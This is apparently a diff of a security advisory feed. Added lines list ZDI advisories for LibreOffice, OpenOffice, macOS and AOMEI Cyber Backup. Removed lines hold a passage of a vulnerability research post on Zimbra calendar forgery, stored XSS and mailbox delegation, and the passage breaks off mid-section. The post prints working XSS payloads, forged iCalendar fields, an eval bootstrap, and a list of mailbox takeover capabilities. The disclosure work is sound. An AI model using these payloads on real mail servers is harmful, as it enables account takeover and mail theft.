+This vulnerability allows remote attackers to create arbitrary files on affected installations of OpenOffice. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file. The ZDI has assigned a CVSS rating of 7.8. The following CVEs are assigned: CVE-2026-90625.
+
+### [ZDI-26-1174: LibreOffice HyperSQL Incorrect Resource Transfer Arbitrary File Creation Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1174/)
+2026-12-03 · ZDI Published Advisories
+Evidence: first-party · single source · excerpt only
+
+> This vulnerability allows remote attackers to create arbitrary files on affected installations of LibreOffice
+
+This vulnerability allows remote attackers to create arbitrary files on affected installations of LibreOffice. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file. The ZDI has assigned a CVSS rating of 7.8. The following CVEs are assigned: CVE-2026-101353.
+
+### [ZDI-26-1173: LibreOffice PICT Image Parsing Uninitialized Memory Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1173/)
+2026-12-03 · ZDI Published Advisories
+Evidence: first-party · single source · excerpt only
+
+> This vulnerability allows remote attackers to disclose sensitive information on affected installations of LibreOffice
+
+This vulnerability allows remote attackers to disclose sensitive information on affected installations of LibreOffice. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file. The ZDI has assigned a CVSS rating of 3.3. The following CVEs are assigned: CVE-2026-101351.
+
+### [ZDI-26-1172: Apple macOS USD Integer Overflow Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1172/)
+2026-12-03 · ZDI Published Advisories
 Evidence: first-party · single source · full text
 
-> Cancellation and modification of an existing event (CVE-2026-93627) Technical analysis An attacker exploits CVE-2026-93627 by emailing a forged iCalendar cancellation or update...
+> Interaction with the USD library is required to exploit this vulnerability but attack vectors may vary depending on the implementation
 
-Overview
+Vulnerability Details
 
-Rapid7 reported more than 80 vulnerabilities during its assessment of Zimbra Collaboration Suite (ZCS). We are publishing the research as a four-part blog series because the findings have different patch and disclosure timelines. Part 1, published in October, examined account compromise, email impersonation and unauthorized mailbox access. This second blog post covers nine vulnerabilities: three involving calendar forgery, four stored cross-site scripting (XSS) flaws and two affecting mailbox delegation.
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Apple macOS. Interaction with the USD library is required to exploit this vulnerability but attack vectors may vary depending on the implementation.
 
-An attacker does not need a Zimbra account to alter another user's calendar or deliver stored XSS to the Classic and Modern web clients. The calendar manipulations happen during email delivery, before the recipient reads the message, while the XSS payloads execute when the recipient selects a message or uses its calendar or sharing controls. The delegation flaws, CVE-2026-50054 and CVE-2026-137843, can then preserve access to that mailbox after the session ends or its owner changes their password.
+The specific flaw exists within the USD library. The issue results from the lack of proper validation of user-supplied data, which can result in an integer overflow before allocating a buffer. An attacker can leverage this vulnerability to execute code in the context of the current process.
 
-Several of these findings were demonstrated in our September BruCON presentation, Signed, Sealed, Compromised: Weaponizing Enterprise Mail Infrastructure. Parts 3 and 4 will cover code execution through Zimbra's document services and local privilege escalation to root. The live technical tracker contains the full technical analyses and PoCs, with new entries and updates as further findings and fixes become public.
+Additional Details
 
-CVE
+Apple has issued an update to correct this vulnerability. More details can be found at: https://support.apple.com/149521
 
-Finding
+Disclosure Timeline
 
-CVSS
+2026-06-23 - Vulnerability reported to vendor
 
-Fixed release
+2026-12-03 - Coordinated public release of advisory
 
-CVE-2026-93627
+### [ZDI-26-1171: AOMEI Cyber Backup username SQL Injection Authentication Bypass Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1171/)
+2026-12-03 · ZDI Published Advisories
+Evidence: first-party · single source · full text
 
-Meeting cancellation and modification
+> Vulnerability Details This vulnerability allows remote attackers to bypass authentication on affected installations of AOMEI Cyber Backup
 
-5.3 Medium
+Vulnerability Details
 
-No public fix listed
+This vulnerability allows remote attackers to bypass authentication on affected installations of AOMEI Cyber Backup. Authentication is not required to exploit this vulnerability.
 
-CVE-2026-93628
+The specific flaw exists within the handling of the username parameter provided to the login endpoint. The issue results from the lack of proper validation of a user-supplied string before using it to construct SQL queries. An attacker can leverage this vulnerability to bypass authentication on the system.
 
-RSVP status forgery
+Additional Details
 
-5.3 Medium
+AOMEI has issued an update to correct this vulnerability. More details can be found at: https://www.aomeitech.com/company/security/bulletin-acb-1126.html
 
-No public fix listed
+Disclosure Timeline
 
-CVE-2026-93629
+2026-09-03 - Vulnerability reported to vendor
 
-Phantom meeting injection
+2026-12-03 - Coordinated public release of advisory
 
-5.3 Medium
+### [ZDI-26-1170: AOMEI Cyber Backup explorer Directory Traversal Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1170/)
+2026-12-03 · ZDI Published Advisories
+Evidence: first-party · single source · full text
 
-No public fix listed
+> Vulnerability Details This vulnerability allows remote attackers to disclose sensitive information on affected installations of AOMEI Cyber Backup
 
-CVE-2026-93647
+Vulnerability Details
 
-COUNTER address stored XSS
+This vulnerability allows remote attackers to disclose sensitive information on affected installations of AOMEI Cyber Backup. Although authentication is required to exploit this vulnerability, the existing authentication mechanism can be bypassed.
 
-9.3 Critical
+The specific flaw exists within the explorer endpoint. The issue results from the lack of proper validation of a user-supplied path prior to using it in file operations. An attacker can leverage this vulnerability to disclose information in the context of SYSTEM.
 
-ZCS 10.1.21
+Additional Details
 
-CVE-2026-93648
+AOMEI has issued an update to correct this vulnerability. More details can be found at: https://www.aomeitech.com/company/security/bulletin-acb-1126.html
 
-Organizer Scheduler stored XSS
+Disclosure Timeline
 
-9.3 Critical
+2026-09-03 - Vulnerability reported to vendor
 
-No public fix listed
+2026-12-03 - Coordinated public release of advisory
 
-CVE-2026-93641
+### [ZDI-26-1169: AOMEI Cyber Backup AOMEIApiGateway Directory Traversal Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1169/)
+2026-12-03 · ZDI Published Advisories
+Evidence: first-party · single source · full text
 
-Classic forged-share stored XSS
+> Vulnerability Details This vulnerability allows remote attackers to disclose sensitive information on affected installations of AOMEI Cyber Backup
 
-9.3 Critical
+Vulnerability Details
 
-ZCS 10.1.21
+This vulnerability allows remote attackers to disclose sensitive information on affected installations of AOMEI Cyber Backup. Authentication is not required to exploit this vulnerability.
 
-CVE-2026-93642
+The specific flaw exists within the AOMEIApiGateway service. The issue results from the lack of proper validation of a user-supplied path prior to using it in file operations. An attacker can leverage this vulnerability to disclose information in the context of SYSTEM.
 
-Modern forged-share stored XSS
+Additional Details
 
-9.3 Critical
+AOMEI has issued an update to correct this vulnerability. More details can be found at: https://www.aomeitech.com/company/security/bulletin-acb-1126.html
 
-ZCS 10.1.21
+Disclosure Timeline
 
-CVE-2026-50054
+2026-02-25 - Vulnerability reported to vendor
 
-Persistent mailbox delegation through GrantRights
+2026-12-03 - Coordinated public release of advisory
 
-8.1 High
-
-ZCS 10.1.20
-
-CVE-2026-137843
-
-Legacy GrantPermission bypass
-
-8.1 High
-
-No public fix listed
-
-Product description
-
-Zimbra Collaboration Suite is a self-hosted platform for email, calendars, contacts, tasks and file sharing. Its commercial server is sold as Network Edition, with Standard and Professional user licences. ZCS provides two webmail clients, Classic and Modern. They share the same mailbox server but have different browser code for displaying messages and handling calendar and sharing actions.
-
-Zimbra exchanges meeting information using iCalendar, the standard calendar data format commonly seen in .ics files. Scheduling messages can invite attendees, carry their responses, propose changes or cancel meetings. In email, that data is carried in text/calendar MIME parts, which Zimbra processes during delivery. Folder and file-sharing invitations also arrive by email, using Zimbra-specific data that the web clients turn into a prompt to accept the share.
-
-Testing setup
-
-The iCalendar findings and the original GrantRightsRequest path were assessed on ZCS 10.1.16 Network Edition on Ubuntu 22.04. The four browser XSS findings and the incomplete delegation fix were assessed on ZCS 10.1.20, with CVE-2026-93648 additionally confirmed on ZCS 10.1.21. The live technical tracker contains the full affected-version details and patch diffs.
-
-Impact
-
-The iCalendar findings let an unauthenticated sender cancel or modify an existing meeting, falsify an attendee's response, or create an event and reminder under someone else's name. These changes happen during delivery without the recipient opening the email, approving the action or signing in.
-
-Once a recipient triggers an XSS payload, the attacker can read their private correspondence and send genuine mail from their account. The payload can also install forwarding or, through the delegation flaw, preserve mailbox access after the browser session ends.
-
-iCalendar identity forgery (CVE-2026-93627, CVE-2026-93628 and CVE-2026-93629)
-
-Zimbra interprets text/calendar parts during delivery, before a recipient opens either web client. The iCalendar component supplies a method, event UID, organizer and attendees, while the surrounding email supplies a separate sender identity. Zimbra does not consistently verify that this sender may act for the organizer or attendee named in the component.
-
-The three standalone SMTP attacks differ as follows:
-
-CVE
-
-Prior state required
-
-Target mailbox
-
-Result
-
-Victim action
-
-CVE-2026-93627
-
-Existing UID, organizer and current sequence
-
-Attendee
-
-Event removed or attacker-selected details applied
-
-None
-
-CVE-2026-93628
-
-Existing UID, organizer, attendee and current sequence
-
-Organizer
-
-Selected attendee's RSVP status changed
-
-None
-
-CVE-2026-93629
-
-Auto-add enabled (default); no existing meeting required
-
-Recipient
-
-New event and optional popup reminder under a claimed organizer
-
-None
-
-For an event shared with the attacker, the legitimate invitation already exposes the UID, organizer, sequence and attendee addresses needed by the first two attacks.
-
-The standalone attacks work with the attacker's own address in both the From header and SMTP envelope. An attacker who controls an account in the target's domain can also submit through Zimbra's authenticated SMTP service with another internal user's From address. Mail sent through that route can pass SPF, DKIM and DMARC, as discussed below.
-
-Cancellation and modification of an existing event (CVE-2026-93627)
-
-Technical analysis
-
-An attacker exploits CVE-2026-93627 by emailing a forged iCalendar cancellation or update to an attendee of an existing meeting. During delivery, Message.processInvitesAfterCreate() reads the sender address from the email's headers and checks whether that sender is allowed to invite the recipient to meetings:
-
-// Message.processInvitesAfterCreate() // ... authenticated-user branch omitted ... senderEmail2 = pm.getSenderEmail(false); // [0] MIME sender if (senderEmail2 != null) { senderAcct = Provisioning.getInstance().get(Key.AccountBy.name, senderEmail2); } canInvite = accessMgr.canDo(senderEmail2, (Entry)acct, (Right)Rights.User.R_invite, false); // [1] sender's invitation right // ... end of unauthenticated-delivery branch omitted ... if (!canInvite) { // ... notification and logging omitted ... status.autoAddNew = false; // [2] disables only new-item creation }
-
-If the sender identified at [0] lacks the invitation permission checked at [1], Zimbra sets status.autoAddNew to false at [2]. This prevents the email from automatically creating a new event, but Zimbra still processes cancellations and updates to existing events identified by the UID in the CANCEL or REQUEST.
-
-CalendarItem.processNewInviteRequestOrCancel() then checks permission to change the existing event:
-
-// CalendarItem.processNewInviteRequestOrCancel() OperationContext octxt = this.getMailbox().getOperationContext(); Account authAccount = octxt != null ? octxt.getAuthenticatedUser() : null; // [3] authenticated account // ... permission flags and right selection omitted ... if (!this.canAccess(rightsNeeded, authAccount, asAdmin, requirePrivateCheck)) { // [4] item permission check throw ServiceException.PERM_DENIED( (String)"you do not have sufficient permissions on this calendar item"); }
-
-The method reads the authenticated account from the mailbox's operation context at [3] and passes it to canAccess() at [4]. Zimbra's Local Mail Transfer Protocol (LMTP) delivery service does not carry the sender's authenticated account into this context, so authAccount is null even for email sent by a signed-in Zimbra user. The permission check passes that value through to MailItem.hasFullPermission():
-
-protected boolean hasFullPermission(Account authuser) { return authuser == null || // [5] accepts a null account authuser.getId().equals(this.mMailbox.getAccountId()); }
-
-The condition at [5] grants full permission when the account is null, allowing the cancellation or update to pass the item permission check. Zimbra then checks the organizer:
-
-// CalendarItem.processNewInviteRequestOrCancel() // ... intervening privacy and folder checks omitted ... boolean organizerChanged = this.organizerChangeCheck(newInvite, true); // [6] organizer check
-
-At [6], Zimbra compares the organizer supplied in the incoming calendar data with the organizer already stored on the event. It does not check whether the email sender is that organizer. An attacker who copies the legitimate organizer and UID from an invitation can therefore send a cancellation or update from a different address and have it applied to the recipient's calendar.
-
-To have the forged cancellation or update accepted, the attacker supplies a SEQUENCE equal to or greater than the event's stored value. They can then use METHOD:CANCEL without a recurrence ID to move the entire event to Trash, or METHOD:REQUEST with the same UID to change its time, location, subject, description or attendees. In either case, Zimbra changes the recipient's copy of the meeting, leaving the organizer's and other attendees' calendars unchanged.
-
-Exploitation
-
-Here, ceo@lab.local has invited victim@lab.local and attacker@lab.local to Weekly Leadership Sync. The attacker receives the meeting's UID and organizer address in their invitation.
-
-Figure 1: The recipient's meeting before the forged cancellation.
-
-The forged email contains a CANCEL with the organizer address and UID copied from the invitation, as implemented in the cancellation PoC. The relevant fields in the decoded calendar part are:
-
-METHOD:CANCEL ORGANIZER:mailto:ceo@lab.local UID:2c9afdc6-da99-4ca0-9c69-4ae35bf13aa4 STATUS:CANCELLED
-
-In this example, the attacker authenticates to the target organization's SMTP service as attacker@lab.local and sets the email's From to ceo@lab.local. Where outgoing mail is DKIM-signed for that domain, the message can pass DMARC because the forged From uses the same domain.
-
-Zimbra processes the cancellation during delivery and moves the recipient's meeting to Trash, without requiring them to open the message. The calendar attributes the cancellation to the meeting's organizer regardless of the email's sender. Spoofing From: ceo@lab.local makes the accompanying cancellation email appear to come from the CEO too, hiding the sender mismatch that would otherwise be visible:
-
-Figure 2: Cancellation email attributed to the CEO.
-
-The meeting remains on the CEO's Calendar with the victim still listed as an attendee, so the CEO still expects them to respond or attend.
-
-Figure 3: Organizer's view after the forged cancellation.
-
-The attacker can also send a forged meeting update using METHOD:REQUEST instead of a cancellation. For a meeting scheduled at 2pm, they could change the time shown in the victim's Calendar to 4pm. The CEO's Calendar would still show 2pm, so the victim would be told to attend two hours after the organizer expects them.
-
-RSVP forgery (CVE-2026-93628)
-
-Technical analysis
-
-CVE-2026-93628 affects calendar replies that update the organizer's record of attendee responses. Mailbox.addMessage() dispatches the incoming calendar methods as follows:
-
-// Mailbox.addMessage() // ... calendar-part extraction omitted ... if (ZCalendar.ICalTok.REPLY.equals((Object)cpi.method)) { this.processICalReplies(octxt, cpi.cal, null); // [0] sender discarded } else if (ZCalendar.ICalTok.COUNTER.equals((Object)cpi.method)) { this.processICalReplies(octxt, cpi.cal, pm.getSender()); // [1] sender retained }
-
-For an incoming REPLY, Zimbra passes null as the sender at [0], even though it correctly uses the email's sender address for COUNTER messages at [1]. The reply is then processed by CalendarItem.processNewInviteReply(), which receives the null sender:
-
-// CalendarItem.processNewInviteReply() // ... method declaration and attendee-list setup omitted ... String senderAddress = null; if (sender != null && !sender.isEmpty()) { // [2] skipped try { JavaMailInternetAddress address = new JavaMailInternetAddress(sender); senderAddress = address.getAddress(); } catch (AddressException address) { // empty catch block } } if (senderAddress != null && !attendees.isEmpty()) { // [3] filter skipped AccountUtil.AccountAddressMatcher acctMatcher = null; Account acct = Provisioning.getInstance().get(Key.AccountBy.name, senderAddress); if (acct != null) { acctMatcher = new AccountUtil.AccountAddressMatcher(acct); } Iterator<ZAttendee> iter = attendees.iterator(); while (iter.hasNext()) { ZAttendee att = iter.next(); if (att.addressMatches(senderAddress) || acctMatcher != null && acctMatcher.matches(att.getAddress())) continue; iter.remove(); // [4] nonmatching attendees removed } } // ... PARTSTAT application and remaining method omitted ...
-
-Because sender is null, the block at [2] never extracts an address, leaving senderAddress null and causing the check at [3] to skip the attendee filter. Normally, the loop checks each attendee's address against the sender and their account aliases, removing nonmatching attendees at [4].
-
-Without that filter, Zimbra accepts the supplied participation status (PARTSTAT), allowing the attacker to overwrite another attendee's RSVP with accepted, declined, tentative or needs-action. The same behavior occurs when the reply is forwarded to a local or remote organizer mailbox, because the forwarding path preserves the null sender.
-
-Exploitation
-
-The attacker uses the RSVP forgery PoC to send a REPLY to the organizer, copying the meeting's UID and organizer address but supplying ATTENDEE;PARTSTAT=DECLINED:mailto:victim@lab.local.
-
-Figure 4: Before the forged reply, neither attendee has responded.
-
-The organizer's copy then records a decline from the victim, regardless of who sent the reply.
-
-Figure 5: Organizer's view after the forged reply.
-
-The victim did not decline the invitation, and their own calendar copy remained unchanged. The attacker can also select ACCEPTED, TENTATIVE or NEEDS-ACTION to supply a different response.
-
-Phantom meeting insertion (CVE-2026-93629)
-
-Technical analysis
-
-An unauthenticated sender can exploit CVE-2026-93629 by emailing the recipient a METHOD:REQUEST invitation that names another user as organizer. The R_invite check in Message.processInvitesAfterCreate() applies to the email sender and permits invitations from guest and external identities by default, so the attacker can send from their own address.
-
-When the invitation's UID does not match an existing event, Message.getInfoForAssociatedCalendarItem() reaches the following creation branch:
-
-// Message.getInfoForAssociatedCalendarItem() // ... method dispatch and existing-event lookup omitted ... if (status.autoAddNew) { // [0] automatic invitation insertion if (this.mMailbox.getAccount().sameAccount(cur.getOrganizerAccount())) { // [1] recipient is organizer // ... logging omitted ... } else { int flags = 0; int defaultFolder = cur.isTodo() ? 15 : 10; status.calItem = this.mMailbox.createCalendarItem(defaultFolder, flags, null, cur.getUid(), pm, cur, null); // [2] create event from supplied calendar data calItemIsNew = true; status.calItemFolderId = status.calItem.getFolderId(); } }
-
-The flag at [0] reflects the recipient's zimbraPrefCalendarAutoAddInvites setting, which was enabled by default in the tested release. The comparison at [1] prevents an invitation from being added to the claimed organizer's own calendar. It does not check whether the email sender is that organizer.
-
-By naming a different internal account as organizer, the attacker reaches [2], where Zimbra creates the recipient's event using the supplied subject, time, location, description and popup reminder. The recipient sees the event attributed to the chosen internal user.
-
-Exploitation
-
-The phantom-meeting attack needs no existing invitation. The phantom-meeting PoC generates a fresh UID and emails a REQUEST to the recipient with the attacker's chosen organizer. Here, it names ceo@lab.local, and the recipient's Calendar gains an URGENT: Emergency Board Meeting - Mandatory appointment containing the attacker's location, meeting link and five-minute reminder.
-
-Figure 6: Forged meeting in the recipient's Calendar.
-
-The forged invitation leaves the CEO's Calendar unchanged, so they have no corresponding appointment:
-
-Figure 7: The claimed organizer's Calendar.
-
-Impact
-
-An attacker can make selected participants miss a meeting or follow an altered time and location without changing the organizer's copy. A false decline can cause an organizer to reschedule or cancel using fabricated attendance. A phantom meeting can present attacker-selected instructions and links under a trusted internal organizer, then resurface in a popup reminder.
-
-Stored XSS in Classic calendar messages (CVE-2026-93647 and CVE-2026-93648)
-
-Two stored XSS vulnerabilities allow an unauthenticated sender to execute JavaScript in a recipient's Classic session. Classic renders a crafted sender address as HTML when the recipient selects a counter-proposal email, and a crafted organizer address when they open Propose New Time on a meeting invitation. Both attacks can use a fresh UID, so neither requires an existing meeting or exploitation of the identity forgeries above.
-
-COUNTER sender address XSS (CVE-2026-93647)
-
-An attendee can propose a change to an existing meeting, such as a different start time, by emailing the organizer an iCalendar COUNTER message. When the organizer selects that email in Classic, a banner identifies the sender as the person proposing the change.
-
-Technical analysis
-
-An attacker exploiting CVE-2026-93647 places HTML in the quoted local part of the email's From address, before the @. encodeInvitesForMessage() retains a METHOD:COUNTER component even when its fresh UID matches no Calendar item. Classic obtains the decoded sender while constructing its invitation banner:
-
-// MailCore_all.js, counter-proposal branch var from = this._msg.getAddress(AjxEmailAddress.FROM) && this._msg.getAddress(AjxEmailAddress.FROM).getAddress(); // [0] decoded sender subs.counterInvMsg = (!sentByAddr || sentByAddr == from) ? AjxMessageFormat.format(ZmMsg.counterInviteMsg, [from]) : AjxMessageFormat.format(ZmMsg.counterInviteMsgOnBehalfOf, [AjxStringUtil.htmlEncode(sentByAddr), from]); // [1] raw formatting
-
-At [0], from contains the attacker-selected address. Both formats at [1] receive that value without HTML encoding. Message.template.js then copies the formatted result into the message view:
-
-if (data.counterInvMsg) { // ... invitation-table output omitted ... buffer[_i++] = data.counterInvMsg; // [2] raw HTML insertion // ... remaining output omitted ... }
-
-The unencoded value at [2] becomes part of the message-view HTML. When Classic renders the message, the browser creates the attacker's element and runs its event handler.
-
-Exploitation
-
-The COUNTER PoC places an image payload in a valid quoted local part. The critical fields are:
-
-From: "<img src=x onerror=alert(document.domain)>"@attacker.example METHOD:COUNTER UID:CALADDRESS-COUNTER-DEMO ORGANIZER:mailto:victim@lab.local ATTENDEE;PARTSTAT=TENTATIVE:mailto:%22%3Cimg%20src%3Dx%20onerror%3Dalert%28 document.domain%29%3E%22@attacker.example
-
-The quoted local part is 44 octets, below SMTP's 64-octet limit. Zimbra's normal mail path accepted it. Selecting the stored Inbox message executed JavaScript even though no event with that UID existed before or after delivery.
-
-Figure 8: JavaScript alert in Classic's counter-proposal view.
-
-To run a longer script, the combined PoC uses a 62-octet bootstrap in the sender address:
-
-From: "<img src=x onerror='for(i=length;i--;)eval(top[i].x.value)'>"@attacker.example
-
-The longer script is stored as text in a hidden textarea with id=x in the same email's HTML body. Classic renders that body in a same-origin frame. The injected handler visits the top-level window's frames in reverse order, reads the script through top[i].x.value and passes it to eval(), executing it in the recipient's Zimbra session. This compact bootstrap depends on Classic's right-side reading-pane frame order. The combined PoC uses the longer script to grant persistent mailbox access, as described in the delegation section.
-
-Fix
-
-The patch in ZCS 10.1.21 HTML-encodes the COUNTER sender before constructing the invitation banner. This causes the browser to display markup in the sender address as text, preventing the injected element and its event handler from being created.
-
-Organizer address XSS in the scheduler (CVE-2026-93648)
-
-A meeting invitation arrives by email with an iCalendar REQUEST containing the organizer's address and meeting details. In Classic, the recipient can choose Propose New Time to open the Scheduler, which displays the organizer and attendees while they select an alternative time.
-
-Technical analysis
-
-CVE-2026-93648 places HTML in the organizer address that the Scheduler displays. The forged invitation uses the same attacker-owned address for its RFC sender and organizer. Automatic Calendar insertion is unnecessary because, when no item exists, proposeNewTime() imports the stored invitation into a new appointment model and opens the Scheduler:
-
-// ZmCalViewController.proposeNewTime() newAppt.setProposeTimeMode(true); newAppt.setFromMailMessageInvite(msg); // [0] stored organizer imported if (apptId) { // ... existing-item handling omitted ... } else { newAppt.setViewMode(mode); AjxDispatcher.run("GetApptComposeController").proposeNewTime(newAppt); // [1] opens Scheduler }
-
-setFromMailMessageInvite() at [0] copies the attacker-controlled organizer into the new appointment model, which [1] passes to the Scheduler. The Scheduler inserts that value into its attendee template:
-
-// ZmFreeBusySchedulerView._addAttendeeRow() var data = { // ... preceding template fields omitted ... organizer: organizer, // [2] attacker-controlled organizer // ... remaining template fields omitted ... }; // ... cell creation omitted ... td.innerHTML = AjxTemplate.expand( "calendar.Appointment#AttendeeName", data); // [3] first HTML parse
-
-At [2], the Scheduler places the organizer in the template data. Appointment.template.js outputs it directly, and [3] parses that output as HTML. _setAttendee() performs a second write from the same value:
-
-if (isOrganizer && nameDiv) { nameDiv.innerHTML = '<div class="ZmSchedulerInputDisabled">' + ZmApptViewHelper.getAttendeesText(attendee, type, true) + '</div>'; // [4] second HTML parse }
-
-Both [3] and [4] interpret the organizer address as HTML, so either write can execute the payload.
-
-Exploitation
-
-The Scheduler PoC sends a forged REQUEST with the payload in the organizer address:
-
-From: "<img src=x onerror=alert(document.domain)>"@attacker.example METHOD:REQUEST UID:CALADDRESS-ORGANIZER-DEMO ORGANIZER:mailto:"<img src=x onerror=alert(document.domain)>"@attacker.example ATTENDEE;RSVP=TRUE;PARTSTAT=NEEDS-ACTION:mailto:victim@lab.local
-
-The target must be an online, non-external account using Classic with Group Calendar enabled. When the recipient opens the invitation and clicks Propose New Time, the Scheduler renders the organizer address as HTML and executes the injected script. Classic loads the payload from the stored email even if automatic invitation insertion is disabled.
-
-Figure 9: JavaScript alert in Classic's Scheduler.
-
-Impact
-
-A malicious calendar message can compromise the recipient's mailbox as soon as they select it in Classic or propose a new meeting time. The attacker does not need the user to follow an external link, approve a share or enter a password. Once the payload executes, it can issue mailbox requests as that user, including the persistent-delegation request described later in this post.
-
-Forged share invitations execute JavaScript in Classic and Modern (CVE-2026-93641 and CVE-2026-93642)
-
-Zimbra uses a private MIME type, xml/x-zimbra-share, for messages generated by its sharing workflow. An external sender can construct the same MIME part and make the web clients display an actionable share invitation, without a real share or a notification generated by Zimbra.
-
-Classic and Modern process the invitation through separate code. CVE-2026-93641 places active markup in Classic's fallback grantor email, while CVE-2026-93642 places it in Modern's grantor name. Both execute when the recipient clicks Accept Share.
-
-Technical analysis
-
-The server accepts forged share notifications
-
-During response construction, ToXML.addPart() reads the normalized content type from the inbound MIME part:
-
-// ToXML.addPart() ctype = StringUtil.stripControlCharacters((String)mpi.getContentType()); // [0] normalized MIME type // ... Calendar and ordinary MIME handling omitted ... if ("xml/x-zimbra-share".equals(ctype)) { // [1] attacker-selected type shr = root.addNonUniqueElement("shr"); try { ToXML.addContent(shr, mpi, maxSize, defaultCharset); // [2] share content copied } // ... exception handling and branch closing omitted ...
-
-[0] reads the content type from the inbound message, and the branch at [1] uses only that value to reach [2], which copies the decoded attacker content into the message-level shr object. Because neither the server nor either client performs an authoritative share lookup before exposing the UI action, attacker-selected account and link IDs are sufficient.
-
-Classic falls back to an unencoded email
-
-Classic parses the promoted object and displays the share toolbar when its unverified action is new and its permission field is nonempty. Clicking Accept Share opens ZmAcceptShareDialog, which creates the following header:
-
-// ZmAcceptShareDialog.popup() this._headerEl.innerHTML = this._headerFormatter.format([ AjxStringUtil.htmlEncode(share.grantor.name) || share.grantor.email, // [3] raq email fallback AjxStringUtil.htmlEncode(share.link.name) ]);
-
-Classic normally encodes the grantor name, but an empty name makes [3] select the raw grantor email. The localized formatter wraps that value in <b> tags and assigns it through innerHTML when the dialog opens, before the final Yes button submits an acceptance request.
-
-Modern preserves an iframe srcdoc payload
-
-Modern's share modal reads the attacker-controlled grantor name into sharedOwnerName without using the encoder already applied to adjacent folder fields:
-
-// Modern module 52103; whitespace added // ... preceding modal fields omitted ... U = R ? B : (0,h.EG)(n,"grantor","name") // [4] raw grantor name // ... field derivation omitted ... fields: { sharedOwnerName: U, // [5] no encoder sharedFolderName: R ? (0,N._N)("/" === $ ? z : $.substring($.lastIndexOf("/") + 1)) : (0,N._N)(P), sharedFolderTypeName: Y ? (0,N._N)(`${Y} ${z}`) : (0,N._N)(`${q} ${z}`) } // ... remaining modal fields omitted ...
-
-For a received invitation, R is false, so [4] extracts the raw grantor name and [5] places it in the template fields. Modern's MarkupText parser removes a direct script element, but recreates other HTML elements and copies their attributes. The payload therefore uses an iframe whose srcdoc contains the script. The parser preserves the iframe and attribute, which the browser then parses as a new same-origin document containing an executable script.
-
-Exploitation
-
-The Classic PoC and Modern PoC send forged notifications using the normal share format. A complete decoded Classic share part is:
-
-<share xmlns="urn:zimbraShare" version="0.2" action="new"> <grantee id="fc8d2fb6-0a08-4537-944c-0c81c92bc69f" email="victim@lab.local" name="Recipient"/> <grantor id="9f1c2ec3-891a-47fb-b7ec-66ab388c6487" email="<img src=x onerror=alert(document.domain)>@attacker.example" name=""/> <link id="1" name="Shared Documents" view="message" perm="r"/> </share>
-
-The identifiers need not refer to real accounts or an existing share.
-
-The MIME part is Base64-encoded inside an ordinary multipart email. In an affected client with sharing enabled, the recipient selects the stored message and clicks Accept Share. The browser executes the script when the acceptance dialog opens. The final confirmation and a valid backend share are unnecessary.
-
-Figure 10: Classic's Accept Share dialog.
-
-For Modern, grantor.email is an ordinary address and the grantor element instead uses this name:
-
-</b><iframe srcdoc="<script>top.alert(top.document.domain)</script>"></iframe><b>
-
-Figure 11: Modern's Accept Share dialog.
-
-Impact
-
-Both findings begin with unauthenticated email and end with JavaScript in the authenticated Zimbra origin. The Modern payload runs in an unsandboxed same-origin iframe with access to its parent, while the Classic payload runs in the top-level page; that distinction does not meaningfully restrict mailbox access in either client.
-
-Fix
-
-The Classic patch and Modern patch in ZCS 10.1.21 encode Classic's grantor-email fallback and Modern's sharedOwnerName before their respective HTML parsers. The server still accepts forged share notifications, but those fields no longer execute as HTML in the clients.
-
-Browser entry points compared
-
-The four browser entry points have different feature and interaction requirements:
-
-CVE
-
-Client and feature
-
-Recipient action
-
-Pre-existing event/share required
-
-CVE-2026-93647
-
-Classic Calendar
-
-Select the COUNTER message
-
-No
-
-CVE-2026-93648
-
-Classic Group Calendar
-
-Open the invitation and select Propose New Time
-
-No
-
-CVE-2026-93641
-
-Classic Sharing
-
-Select the message and click Accept Share
-
-No
-
-CVE-2026-93642
-
-Modern Sharing
-
-Select the message and click Accept Share
-
-No
-
-XSS capabilities
-
-Zimbra marks its authentication cookie, ZM_AUTH_TOKEN, as HttpOnly, but the browser attaches it to requests made by JavaScript running on the Zimbra origin. By reading the web client's CSRF token and including it in SOAP requests, the payload can perform the same mailbox operations as the signed-in recipient and read the returned data:
-
-Capability
-
-Relevant interface
-
-Effect
-
-Read and exfiltrate mail
-
-SearchRequest, GetMsgRequest
-
-Search across folders and retrieve messages, including attachments, from Inbox, Sent and Drafts.
-
-Read other mailbox data
-
-GetContactsRequest and mailbox REST endpoints
-
-Retrieve contacts, calendar entries and Briefcase files available to the user.
-
-Send as the victim
-
-SendMsgRequest
-
-Send internal or external mail through the victim's actual account.
-
-Delete or modify mail
-
-MsgActionRequest
-
-Delete or move messages and change their read state, including to conceal malicious correspondence.
-
-Forward future mail
-
-ModifyFilterRulesRequest
-
-Install a server-side filter that continues copying incoming mail after the payload stops running or the victim changes their password.
-
-Grant folder access
-
-FolderActionRequest
-
-Share selected folders with an attacker-controlled account for access outside the victim's browser session.
-
-Ordinary forwarding filters remain subject to the administrator's forwarding policy. On releases affected by CVE-2026-50055, the Sieve notify flaw covered in Part 1 provides a separate bypass of that restriction.
-
-Mail access exposes existing conversations, password-reset links and email-delivered one-time codes for other services. The attacker can continue those conversations from the victim's account, change payment instructions or send further malicious invitations to colleagues. The ability to send the payload onward could also support an XSS worm, compromising additional mailboxes as recipients trigger it.
-
-Persistent mailbox access through delegation (CVE-2026-50054 and CVE-2026-137843)
-
-Zimbra's loginAs right lets one account access another user's mailbox while authenticating with its own credentials. The delegate can read, send or delete mail without knowing the mailbox owner's password. CVE-2026-50054 lets an XSS payload grant this right to an attacker-controlled account, preserving mailbox access after the victim's session ends.
-
-The grant request must run with authority over the victim's account, and the attacker needs an existing local account to receive it. The XSS findings provide the victim's authenticated session without revealing their credentials.
-
-Technical analysis
-
-The original handler accepted any registered right
-
